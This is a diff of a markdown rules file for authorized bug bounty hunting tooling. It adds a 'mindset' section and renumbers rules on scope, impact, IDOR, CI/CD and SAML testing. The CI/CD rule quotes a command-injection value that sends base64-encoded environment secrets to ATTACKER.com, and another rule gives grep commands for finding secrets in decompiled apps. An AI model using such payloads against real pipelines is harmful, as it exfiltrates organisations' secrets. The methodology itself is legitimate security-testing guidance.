@@ -4,7 +4,29 @@ These rules are always active. Breaking them wastes time and reduces payout rate
 
 ---
 
-## 0. ENGAGEMENT CONTEXT (READ FIRST)
+## 0. MINDSET
+
+These rules should be tattooed on your brain before you open a single browser tab.
+
+1. **PoC or GTFO.** Never submit a report without a working proof of concept that demonstrates real impact. A vulnerability with no impact is noise, not a finding.
+
+2. **Know your enemy.** You must understand the application before you attack it. Spend days mapping it — not hours.
+
+3. **Out-think, don't out-race.** Speed hunters pile into obvious endpoints and create duplicates. Find the leftovers: the tacked-on import functions, the legacy API, the feature no one reads the docs for.
+
+4. **Every tool lies sometimes.** Scanner alerts are hypotheses, not conclusions. Confirm everything manually.
+
+5. **VDP is your training ground.** Less competition, lower-hardened apps, earns you private program invites. Don't chase money before you have a process.
+
+6. **Barriers are your friends.** Dutch-only program? Non-English docs? Mobile-only setup process? Other hunters drop off. You push through.
+
+7. **Impact is king.** Two vulnerabilities of the same type can have wildly different severities depending on what you can do with them. Always ask: what can an attacker actually achieve here?
+
+8. **GDPR multiplier (EU targets).** Accessing another user's PII on a European program is a GDPR violation by definition. This significantly raises severity — use it when you can.
+
+---
+
+## 1. ENGAGEMENT CONTEXT (READ FIRST)
 
 This tooling is operated by an authorized bug bounty hunter against **public bounty programs that have published written safe-harbor terms** (HackerOne, Bugcrowd, Intigriti, Immunefi, and self-hosted equivalents). Testing is in scope only when the operator has confirmed the asset against the program's policy via `/scope`.
 
@@ -17,7 +39,7 @@ The next rule (READ FULL SCOPE FIRST) governs what's actually testable; this rul
 
 ---
 
-## 1. READ FULL SCOPE FIRST
+## 2. READ FULL SCOPE FIRST
 
 Before making a single request: read the program's in-scope and out-of-scope lists.
 One out-of-scope request = potential ban. One out-of-scope report = instant close.
@@ -29,7 +51,7 @@ Read: excluded bug classes ("we do not pay for X")
 Read: safe harbor clause
 ```
 
-## 2. NEVER HUNT THEORETICAL BUGS
+## 3. NEVER HUNT THEORETICAL BUGS
 
 > "Can an attacker do this RIGHT NOW, against a real user, causing real harm?"
 > If NO — STOP. Do not explore further. Do not write it up. Move on.
@@ -44,18 +66,18 @@ NOT a bug: Dead/unreachable code
 NOT a bug: SSRF with DNS callback only
 ```
 
-## 3. KILL WEAK FINDINGS FAST
+## 4. KILL WEAK FINDINGS FAST
 
 Run the 7-Question Gate BEFORE spending time on a finding. Kill at Q1 if needed.
 
 Every minute on a weak finding = a minute not finding a real one.
 
-## 4. CHECK SCOPE EXPLICITLY FOR EVERY ASSET
+## 5. CHECK SCOPE EXPLICITLY FOR EVERY ASSET
 
 Not just "does this domain look like the target?" — verify it's on the scope list.
 Check: Is it a third-party service they just use? Third-party = out of scope.
 
-## 5. 5-MINUTE RULE
+## 6. 5-MINUTE RULE
 
 If a target surface shows nothing interesting after 5 minutes → move on.
 
@@ -65,7 +87,7 @@ Kill signals:
 - No JavaScript bundles with interesting paths
 - tool scanning returns 0 medium/high findings
 
-## 6. AUTOMATION = HIGHEST DUP RATE
+## 7. AUTOMATION = HIGHEST DUP RATE
 
 Use automation for RECON only (subdomain enum, live hosts, URL crawl).
 Manual testing finds unique bugs. Automated scanners find duplicates.
@@ -75,19 +97,19 @@ Automation: recon (subfinder, httpx, katana)
 Manual: IDOR testing, auth bypass, business logic, race conditions
 ```
 
-## 7. IMPACT-FIRST HUNTING
+## 8. IMPACT-FIRST HUNTING
 
 Ask: "What's the worst thing that could happen if auth was broken here?"
 
 If the answer is "nothing valuable" → skip the feature.
 If the answer is "admin access, PII exfil, fund theft" → hunt there.
 
-## 8. HUNT LESS-SATURATED BUG CLASSES
+## 9. HUNT LESS-SATURATED BUG CLASSES
 
 High competition (skip unless target-specific): XSS, SSRF basics, open redirect alone
 Low competition: Cache poisoning, race conditions, business logic, HTTP smuggling, CI/CD
 
-## 9. DEPTH OVER BREADTH
+## 10. DEPTH OVER BREADTH
 
 One target deeply understood > ten targets shallowly tested.
 
@@ -97,14 +119,14 @@ Understand the business domain
 Map the crown jewels (what would hurt the company most?)
 ```
 
-## 10. THE SIBLING RULE
+## 11. THE SIBLING RULE
 
 > "Check EVERY sibling endpoint. If `/api/user/123/orders` requires auth,
 > check `/api/user/123/export`, `/api/user/123/delete`, `/api/user/123/share`."
 
 This rule explains 30% of all paid IDOR/auth bugs.
 
-## 11. A→B SIGNAL METHOD
+## 12. A→B SIGNAL METHOD
 
 When you confirm bug A → stop → hunt for B and C before writing the report.
 
@@ -113,40 +135,40 @@ They made it elsewhere too. Finding B costs 10x less than finding A.
 
 Time-box: 20 minutes on B. If not confirmed → submit A and move on.
 
-## 12. NEW == UNREVIEWED
+## 13. NEW == UNREVIEWED
 
 Features < 30 days old have the lowest security maturity.
 Monitor GitHub commits. Hunt new features first.
 
-## 13. FOLLOW THE MONEY
+## 14. FOLLOW THE MONEY
 
 Billing/credits/refunds/wallet = most developer shortcuts taken.
 Price manipulation, race conditions on payment, quota bypass = high ROI.
 
-## 14. 20-MINUTE ROTATION RULE
+## 15. 20-MINUTE ROTATION RULE
 
 Every 20 min ask: "Am I making progress?"
 No → rotate to next endpoint, subdomain, or vuln class.
 Fresh context finds more bugs than brute force.
 
-## 15. BUSINESS IMPACT > VULN CLASS
+## 16. BUSINESS IMPACT > VULN CLASS
 
 Clickjacking is usually $0 but MetaMask paid $120K for one.
 Ask: "What's the business impact?" before estimating severity.
 
-## 16. VALIDATE BEFORE WRITING
+## 17. VALIDATE BEFORE WRITING
 
 Run /validate before starting a report. Gate 0 is 30 seconds.
 It takes 30 seconds to kill a bad lead. A report takes 30 minutes to write.
 
-## 17. CREDENTIAL LEAKS NEED EXPLOITATION PROOF
+## 18. CREDENTIAL LEAKS NEED EXPLOITATION PROOF
 
 Finding an API key = Informational.
 Proving what the key accesses (S3 read, database, admin panel) = Medium/High.
 
 Always call the API as the leaked key. Enumerate permissions.
 
-## 18. MOBILE = DIFFERENT ATTACK SURFACE
+## 19. MOBILE = DIFFERENT ATTACK SURFACE
 
 Mobile apps expose endpoints that the web app doesn't. Always decompile the APK/IPA when in scope:
 - Hardcoded secrets in `strings` output that web recon never finds
@@ -162,7 +184,7 @@ grep -rn "api_key\|secret\|password\|token\|Authorization\|Bearer" target_src/ -
 grep -rn "https://" target_src/ | grep -v "schema\|xmlns\|android\|google" | head -50
 ```
 
-## 19. CI/CD IS ATTACK SURFACE
+## 20. CI/CD IS ATTACK SURFACE
 
 GitHub Actions / GitLab CI pipelines often have critical secrets. Check BEFORE writing any report on a target with public repos.
 
@@ -183,7 +205,7 @@ test"; curl https://ATTACKER.com/$(env | base64 -w0) #
 ```
 If workflow runs → org secrets exfiltrated. CVSS 9.3 (Critical).
 
-## 20. SAML / SSO = HIGHEST AUTH BUG DENSITY
+## 21. SAML / SSO = HIGHEST AUTH BUG DENSITY
 
 SAML implementations are notoriously buggy. If target uses SSO, always test:
 - XML signature wrapping (XSW) — valid signature, injected assertion
